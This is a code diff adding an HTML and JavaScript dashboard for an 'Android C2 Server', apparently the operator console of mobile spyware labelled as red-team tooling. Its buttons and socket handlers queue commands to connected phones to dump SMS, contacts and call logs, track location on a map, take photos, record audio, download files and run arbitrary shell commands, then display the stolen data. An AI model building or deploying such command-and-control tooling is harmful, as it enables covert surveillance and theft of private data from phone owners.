@@ -1,0 +1,746 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Android C2 Server | Red Team Recon</title>
+    <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
+    <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+    <script src="https://cdn.socket.io/4.5.4/socket.io.min.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #0a0a0a;
+            color: #e0e0e0;
+            height: 100vh;
+            overflow: hidden;
+        }
+        #header {
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            padding: 12px 24px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 2px solid #e94560;
+            box-shadow: 0 4px 20px rgba(233, 69, 96, 0.2);
+        }
+        #header h1 {
+            font-size: 22px;
+            color: #e94560;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        #header .status {
+            display: flex;
+            gap: 20px;
+            font-size: 13px;
+        }
+        .status-item {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .status-dot {
+            width: 8px; height: 8px;
+            border-radius: 50%;
+            background: #00d26a;
+            box-shadow: 0 0 8px #00d26a;
+            animation: pulse 2s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.4; }
+        }
+        #main {
+            display: flex;
+            height: calc(100vh - 60px);
+        }
+        #sidebar {
+            width: 280px;
+            background: #111;
+            border-right: 1px solid #222;
+            display: flex;
+            flex-direction: column;
+        }
+        #sidebar-header {
+            padding: 16px;
+            background: #1a1a2e;
+            border-bottom: 1px solid #333;
+            font-size: 14px;
+            font-weight: bold;
+            color: #e94560;
+        }
+        #device-list {
+            flex: 1;
+            overflow-y: auto;
+            padding: 8px;
+        }
+        .device-card {
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 8px;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .device-card:hover {
+            border-color: #e94560;
+            background: #1f1f1f;
+        }
+        .device-card.active {
+            border-color: #e94560;
+            background: #1a0a0a;
+        }
+        .device-card .device-name {
+            font-weight: bold;
+            font-size: 13px;
+            margin-bottom: 4px;
+        }
+        .device-card .device-meta {
+            font-size: 11px;
+            color: #888;
+            display: flex;
+            justify-content: space-between;
+        }
+        .device-card .online { color: #00d26a; }
+        .device-card .offline { color: #e94560; }
+        #content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+        #tabs {
+            display: flex;
+            background: #111;
+            border-bottom: 1px solid #333;
+            overflow-x: auto;
+        }
+        .tab {
+            padding: 12px 20px;
+            cursor: pointer;
+            border-bottom: 2px solid transparent;
+            font-size: 13px;
+            white-space: nowrap;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            transition: all 0.2s;
+        }
+        .tab:hover { background: #1a1a1a; }
+        .tab.active {
+            border-bottom-color: #e94560;
+            color: #e94560;
+            background: #1a0a0a;
+        }
+        .tab-content {
+            display: none;
+            flex: 1;
+            overflow-y: auto;
+            padding: 16px;
+        }
+        .tab-content.active { display: block; }
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+            font-size: 13px;
+        }
+        .data-table th {
+            background: #1a1a2e;
+            padding: 10px;
+            text-align: left;
+            border-bottom: 2px solid #e94560;
+            font-weight: 600;
+            position: sticky;
+            top: 0;
+        }
+        .data-table td {
+            padding: 10px;
+            border-bottom: 1px solid #222;
+        }
+        .data-table tr:hover { background: #1a1a1a; }
+        #map-container {
+            height: 100%;
+            border-radius: 8px;
+            overflow: hidden;
+        }
+        #map { height: 100%; width: 100%; }
+        #terminal {
+            background: #0a0a0a;
+            border: 1px solid #333;
+            border-radius: 8px;
+            height: calc(100% - 60px);
+            overflow-y: auto;
+            padding: 12px;
+            font-family: 'Consolas', 'Monaco', monospace;
+            font-size: 13px;
+            line-height: 1.5;
+        }
+        .terminal-line {
+            margin-bottom: 8px;
+        }
+        .terminal-prompt {
+            color: #00d26a;
+        }
+        .terminal-command {
+            color: #e94560;
+        }
+        .terminal-output {
+            color: #ccc;
+            white-space: pre-wrap;
+            margin-left: 20px;
+        }
+        #shell-input-area {
+            display: flex;
+            gap: 8px;
+            margin-top: 12px;
+        }
+        #shell-input {
+            flex: 1;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            color: #e0e0e0;
+            padding: 10px 14px;
+            border-radius: 6px;
+            font-family: monospace;
+            font-size: 13px;
+        }
+        #shell-input:focus {
+            outline: none;
+            border-color: #e94560;
+        }
+        .btn {
+            padding: 10px 20px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 13px;
+            font-weight: 600;
+            transition: all 0.2s;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .btn-primary {
+            background: #e94560;
+            color: white;
+        }
+        .btn-primary:hover { background: #d63a54; }
+        .btn-secondary {
+            background: #1a1a2e;
+            color: #e0e0e0;
+            border: 1px solid #333;
+        }
+        .btn-secondary:hover { background: #222; }
+        .file-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 12px;
+        }
+        .file-card {
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 16px;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .file-card:hover {
+            border-color: #e94560;
+            transform: translateY(-2px);
+        }
+        .file-icon {
+            font-size: 32px;
+            color: #e94560;
+            margin-bottom: 8px;
+        }
+        .file-name {
+            font-size: 12px;
+            word-break: break-all;
+        }
+        .file-size {
+            font-size: 11px;
+            color: #888;
+            margin-top: 4px;
+        }
+        .media-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+            gap: 16px;
+        }
+        .media-item {
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 8px;
+            overflow: hidden;
+        }
+        .media-item img {
+            width: 100%;
+            height: 200px;
+            object-fit: cover;
+        }
+        .media-item .media-info {
+            padding: 12px;
+            font-size: 12px;
+        }
+        .info-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(250px, 1fr));
+            gap: 16px;
+        }
+        .info-card {
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 16px;
+        }
+        .info-card h3 {
+            color: #e94560;
+            font-size: 13px;
+            margin-bottom: 12px;
+            text-transform: uppercase;
+        }
+        .info-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 6px 0;
+            border-bottom: 1px solid #222;
+            font-size: 13px;
+        }
+        .info-item:last-child { border-bottom: none; }
+        .info-label { color: #888; }
+        .info-value { color: #e0e0e0; font-weight: 500; }
+        .empty-state {
+            text-align: center;
+            padding: 60px;
+            color: #555;
+        }
+        .empty-state i {
+            font-size: 48px;
+            margin-bottom: 16px;
+            color: #333;
+        }
+        ::-webkit-scrollbar { width: 6px; height: 6px; }
+        ::-webkit-scrollbar-track { background: #0a0a0a; }
+        ::-webkit-scrollbar-thumb { background: #333; border-radius: 3px; }
+        ::-webkit-scrollbar-thumb:hover { background: #e94560; }
+        #toast-container {
+            position: fixed;
+            top: 70px;
+            right: 20px;
+            z-index: 10000;
+        }
+        .toast {
+            background: #1a1a2e;
+            border-left: 3px solid #e94560;
+            padding: 12px 20px;
+            margin-bottom: 8px;
+            border-radius: 4px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.5);
+            animation: slideIn 0.3s ease;
+            font-size: 13px;
+            min-width: 250px;
+        }
+        @keyframes slideIn {
+            from { transform: translateX(100%); opacity: 0; }
+            to { transform: translateX(0); opacity: 1; }
+        }
+        .cmd-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(150px, 1fr));
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        .cmd-btn {
+            background: #1a1a2e;
+            border: 1px solid #333;
+            color: #e0e0e0;
+            padding: 12px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 12px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 6px;
+            transition: all 0.2s;
+        }
+        .cmd-btn:hover {
+            border-color: #e94560;
+            background: #1a0a0a;
+        }
+        .cmd-btn i { font-size: 20px; color: #e94560; }
+    </style>
+</head>
+<body>
+    <div id="header">
+        <h1><i class="fas fa-shield-alt"></i> Android C2 Server</h1>
+        <div class="status">
+            <div class="status-item">
+                <div class="status-dot"></div>
+                <span id="server-status">Server Online</span>
+            </div>
+            <div class="status-item">
+                <i class="fas fa-mobile-alt" style="color:#e94560"></i>
+                <span id="device-count">0 Devices</span>
+            </div>
+            <div class="status-item">
+                <i class="fas fa-clock" style="color:#e94560"></i>
+                <span id="last-update">--:--:--</span>
+            </div>
+        </div>
+    </div>
+
+    <div id="main">
+        <div id="sidebar">
+            <div id="sidebar-header">
+                <i class="fas fa-list"></i> Connected Devices
+            </div>
+            <div id="device-list">
+                <div class="empty-state">
+                    <i class="fas fa-mobile-alt"></i>
+                    <p>No devices connected</p>
+                    <p style="font-size:11px;margin-top:8px">Waiting for Android payload...</p>
+                </div>
+            </div>
+        </div>
+
+        <div id="content">
+            <div id="tabs">
+                <div class="tab active" data-tab="overview"><i class="fas fa-info-circle"></i> Overview</div>
+                <div class="tab" data-tab="location"><i class="fas fa-map-marker-alt"></i> Location</div>
+                <div class="tab" data-tab="sms"><i class="fas fa-comment"></i> SMS</div>
+                <div class="tab" data-tab="contacts"><i class="fas fa-address-book"></i> Contacts</div>
+                <div class="tab" data-tab="calls"><i class="fas fa-phone"></i> Call Logs</div>
+                <div class="tab" data-tab="files"><i class="fas fa-folder"></i> Files</div>
+                <div class="tab" data-tab="camera"><i class="fas fa-camera"></i> Camera</div>
+                <div class="tab" data-tab="mic"><i class="fas fa-microphone"></i> Mic</div>
+                <div class="tab" data-tab="apps"><i class="fas fa-th"></i> Apps</div>
+                <div class="tab" data-tab="shell"><i class="fas fa-terminal"></i> Shell</div>
+            </div>
+
+            <div class="tab-content active" id="tab-overview">
+                <div class="cmd-grid">
+                    <button class="cmd-btn" onclick="sendCmd('dump_sms')"><i class="fas fa-comment"></i>Dump SMS</button>
+                    <button class="cmd-btn" onclick="sendCmd('dump_contacts')"><i class="fas fa-address-book"></i>Dump Contacts</button>
+                    <button class="cmd-btn" onclick="sendCmd('dump_calls')"><i class="fas fa-phone"></i>Dump Calls</button>
+                    <button class="cmd-btn" onclick="sendCmd('get_location')"><i class="fas fa-map-marker-alt"></i>Get Location</button>
+                    <button class="cmd-btn" onclick="sendCmd('list_files')"><i class="fas fa-folder"></i>List Files</button>
+                    <button class="cmd-btn" onclick="sendCmd('take_photo')"><i class="fas fa-camera"></i>Take Photo</button>
+                    <button class="cmd-btn" onclick="sendCmd('record_audio')"><i class="fas fa-microphone"></i>Record Audio</button>
+                    <button class="cmd-btn" onclick="sendCmd('list_apps')"><i class="fas fa-th"></i>List Apps</button>
+                    <button class="cmd-btn" onclick="sendCmd('device_info')"><i class="fas fa-info"></i>Device Info</button>
+                    <button class="cmd-btn" onclick="sendCmd('vibrate')"><i class="fas fa-mobile"></i>Vibrate</button>
+                </div>
+
+                <div id="overview-content">
+                    <div class="empty-state">
+                        <i class="fas fa-hand-pointer"></i>
+                        <p>Select a device and use the command buttons above</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-location">
+                <div id="map-container">
+                    <div id="map"></div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-sms">
+                <div id="sms-content">
+                    <div class="empty-state">
+                        <i class="fas fa-comment"></i>
+                        <p>No SMS data yet. Click "Dump SMS" in Overview.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-contacts">
+                <div id="contacts-content">
+                    <div class="empty-state">
+                        <i class="fas fa-address-book"></i>
+                        <p>No contacts yet. Click "Dump Contacts" in Overview.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-calls">
+                <div id="calls-content">
+                    <div class="empty-state">
+                        <i class="fas fa-phone"></i>
+                        <p>No call logs yet. Click "Dump Calls" in Overview.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-files">
+                <div id="files-content">
+                    <div class="empty-state">
+                        <i class="fas fa-folder"></i>
+                        <p>No file data yet. Click "List Files" in Overview.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-camera">
+                <div id="camera-content">
+                    <div class="empty-state">
+                        <i class="fas fa-camera"></i>
+                        <p>No photos yet. Click "Take Photo" in Overview.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-mic">
+                <div id="mic-content">
+                    <div class="empty-state">
+                        <i class="fas fa-microphone"></i>
+                        <p>No recordings yet. Click "Record Audio" in Overview.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-apps">
+                <div id="apps-content">
+                    <div class="empty-state">
+                        <i class="fas fa-th"></i>
+                        <p>No app data yet. Click "List Apps" in Overview.</p>
+                    </div>
+                </div>
+            </div>
+
+            <div class="tab-content" id="tab-shell">
+                <div id="terminal"></div>
+                <div id="shell-input-area">
+                    <input type="text" id="shell-input" placeholder="Enter shell command..." onkeypress="if(event.key==='Enter')executeShell()">
+                    <button class="btn btn-primary" onclick="executeShell()"><i class="fas fa-play"></i> Execute</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div id="toast-container"></div>
+
+    <script>
+        const socket = io();
+        let currentDevice = null;
+        let deviceMap = null;
+        let deviceMarker = null;
+        let mapInitialized = false;
+
+        function initMap() {
+            if (mapInitialized) return;
+            deviceMap = L.map('map').setView([-37.8136, 144.9631], 13);
+            L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
+                attribution: 'OpenStreetMap',
+                maxZoom: 19
+            }).addTo(deviceMap);
+            mapInitialized = true;
+        }
+
+        document.querySelectorAll('.tab').forEach(tab => {
+            tab.addEventListener('click', () => {
+                document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+                document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+                tab.classList.add('active');
+                document.getElementById('tab-' + tab.dataset.tab).classList.add('active');
+                if (tab.dataset.tab === 'location') {
+                    setTimeout(initMap, 100);
+                }
+            });
+        });
+
+        function showToast(message, type='info') {
+            const container = document.getElementById('toast-container');
+            const toast = document.createElement('div');
+            toast.className = 'toast';
+            toast.innerHTML = '<i class="fas fa-info-circle" style="color:#e94560;margin-right:8px"></i>' + message;
+            container.appendChild(toast);
+            setTimeout(() => toast.remove(), 4000);
+        }
+
+        function selectDevice(deviceId) {
+            currentDevice = deviceId;
+            document.querySelectorAll('.device-card').forEach(c => c.classList.remove('active'));
+            document.querySelector('.device-card[data-id="' + deviceId + '"]').classList.add('active');
+            showToast('Selected device: ' + deviceId.substring(0, 8) + '...');
+        }
+
+        function sendCmd(command, params={}) {
+            if (!currentDevice) {
+                showToast('Please select a device first!');
+                return;
+            }
+            fetch('/api/device/' + currentDevice + '/command', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({command, params})
+            }).then(r => r.json()).then(data => {
+                showToast('Command "' + command + '" queued for device');
+            });
+        }
+
+        function executeShell() {
+            const input = document.getElementById('shell-input');
+            const cmd = input.value.trim();
+            if (!cmd) return;
+            if (!currentDevice) {
+                showToast('Please select a device first!');
+                return;
+            }
+
+            const terminal = document.getElementById('terminal');
+            terminal.innerHTML += '<div class="terminal-line"><span class="terminal-prompt">$</span> <span class="terminal-command">' + cmd + '</span></div>';
+            terminal.scrollTop = terminal.scrollHeight;
+
+            sendCmd('shell', {command: cmd});
+            input.value = '';
+        }
+
+        socket.on('connect', () => {
+            document.getElementById('server-status').textContent = 'Server Online';
+            showToast('Connected to C2 server');
+        });
+
+        socket.on('disconnect', () => {
+            document.getElementById('server-status').textContent = 'Server Offline';
+        });
+
+        socket.on('device_list', (data) => {
+            updateDeviceList(data.devices);
+        });
+
+        socket.on('device_connected', (data) => {
+            showToast('Device connected: ' + data.device_id.substring(0, 8));
+            fetchDevices();
+        });
+
+        socket.on('data_received', (data) => {
+            showToast(data.type.toUpperCase() + ' received (' + data.count + ' items)');
+            if (data.type === 'sms') fetchData('sms');
+            if (data.type === 'contacts') fetchData('contacts');
+            if (data.type === 'call_logs') fetchData('calls');
+            if (data.type === 'files') fetchData('files');
+            if (data.type === 'apps') fetchData('apps');
+        });
+
+        socket.on('location_update', (data) => {
+            if (mapInitialized && data.lat && data.lng) {
+                if (deviceMarker) deviceMap.removeLayer(deviceMarker);
+                deviceMarker = L.marker([data.lat, data.lng]).addTo(deviceMap);
+                deviceMarker.bindPopup('Device: ' + data.device_id.substring(0,8) + '<br>Accuracy: ' + data.accuracy + 'm').openPopup();
+                deviceMap.setView([data.lat, data.lng], 16);
+            }
+        });
+
+        socket.on('shell_output', (data) => {
+            const terminal = document.getElementById('terminal');
+            terminal.innerHTML += '<div class="terminal-line"><span class="terminal-output">' + data.output + '</span></div>';
+            terminal.scrollTop = terminal.scrollHeight;
+        });
+
+        function fetchDevices() {
+            fetch('/api/devices').then(r => r.json()).then(data => {
+                updateDeviceList(data.devices);
+            });
+        }
+
+        function updateDeviceList(devices) {
+            const list = document.getElementById('device-list');
+            document.getElementById('device-count').textContent = devices.length + ' Device' + (devices.length!==1?'s':'');
+
+            if (devices.length === 0) {
+                list.innerHTML = '<div class="empty-state"><i class="fas fa-mobile-alt"></i><p>No devices connected</p></div>';
+                return;
+            }
+
+            list.innerHTML = devices.map(d => {
+                const timeStr = d.last_seen ? d.last_seen.split('T')[1].split('.')[0] : 'Never';
+                return '<div class="device-card ' + (currentDevice===d.device_id?'active':'') + '" data-id="' + d.device_id + '" onclick="selectDevice('' + d.device_id + '')">' +
+                    '<div class="device-name"><i class="fas fa-mobile-alt" style="color:#e94560;margin-right:6px"></i>' + (d.device_info.model || d.device_id.substring(0,12)) + '</div>' +
+                    '<div class="device-meta">' +
+                    '<span class="' + d.status + '"><i class="fas fa-circle" style="font-size:6px;margin-right:4px"></i>' + d.status.toUpperCase() + '</span>' +
+                    '<span>' + timeStr + '</span>' +
+                    '</div></div>';
+            }).join('');
+        }
+
+        function fetchData(type) {
+            if (!currentDevice) return;
+            fetch('/api/device/' + currentDevice + '/' + type).then(r => r.json()).then(data => {
+                renderData(type, data);
+            });
+        }
+
+        function renderData(type, data) {
+            const container = document.getElementById(type + '-content');
+            if (!container) return;
+
+            if (type === 'sms' && data.sms) {
+                if (data.sms.length === 0) {
+                    container.innerHTML = '<div class="empty-state"><i class="fas fa-comment"></i><p>No SMS data available</p></div>';
+                    return;
+                }
+                container.innerHTML = '<table class="data-table"><thead><tr><th>From/To</th><th>Message</th><th>Date</th><th>Type</th></tr></thead><tbody>' +
+                    data.sms.map(s => '<tr><td>' + s.address + '</td><td>' + s.body + '</td><td>' + s.date + '</td><td>' + s.type + '</td></tr>').join('') +
+                    '</tbody></table>';
+            }
+
+            if (type === 'contacts' && data.contacts) {
+                if (data.contacts.length === 0) {
+                    container.innerHTML = '<div class="empty-state"><i class="fas fa-address-book"></i><p>No contacts available</p></div>';
+                    return;
+                }
+                container.innerHTML = '<table class="data-table"><thead><tr><th>Name</th><th>Phone</th><th>Email</th></tr></thead><tbody>' +
+                    data.contacts.map(c => '<tr><td>' + c.name + '</td><td>' + c.phone + '</td><td>' + (c.email||'-') + '</td></tr>').join('') +
+                    '</tbody></table>';
+            }
+
+            if (type === 'calls' && data.call_logs) {
+                if (data.call_logs.length === 0) {
+                    container.innerHTML = '<div class="empty-state"><i class="fas fa-phone"></i><p>No call logs available</p></div>';
+                    return;
+                }
+                container.innerHTML = '<table class="data-table"><thead><tr><th>Number</th><th>Duration</th><th>Type</th><th>Date</th></tr></thead><tbody>' +
+                    data.call_logs.map(c => '<tr><td>' + c.number + '</td><td>' + c.duration + 's</td><td>' + c.type + '</td><td>' + c.date + '</td></tr>').join('') +
+                    '</tbody></table>';
+            }
+
+            if (type === 'files' && data.files) {
+                if (data.files.length === 0) {
+                    container.innerHTML = '<div class="empty-state"><i class="fas fa-folder"></i><p>No files listed</p></div>';
+                    return;
+                }
+                container.innerHTML = '<div class="file-grid">' +
+                    data.files.map(f => '<div class="file-card" onclick="sendCmd('download_file',{path:'' + f.path + ''})">' +
+                    '<div class="file-icon"><i class="fas fa-file"></i></div>' +
+                    '<div class="file-name">' + f.name + '</div>' +
+                    '<div class="file-size">' + (f.size || 'Unknown size') + '</div></div>').join('') +
+                    '</div>';
+            }
+
+            if (type === 'apps' && data.apps) {
+                if (data.apps.length === 0) {
+                    container.innerHTML = '<div class="empty-state"><i class="fas fa-th"></i><p>No apps listed</p></div>';
+                    return;
+                }
+                container.innerHTML = '<table class="data-table"><thead><tr><th>App Name</th><th>Package</th></tr></thead><tbody>' +
+                    data.apps.map(a => '<tr><td>' + a.name + '</td><td>' + a.package + '</td></tr>').join('') +
+                    '</tbody></table>';
+            }
+        }
+
+        setInterval(() => {
+            document.getElementById('last-update').textContent = new Date().toLocaleTimeString();
+        }, 1000);
+
+        fetchDevices();
+        setInterval(fetchDevices, 10000);
+    </script>
+</body>
+</html>
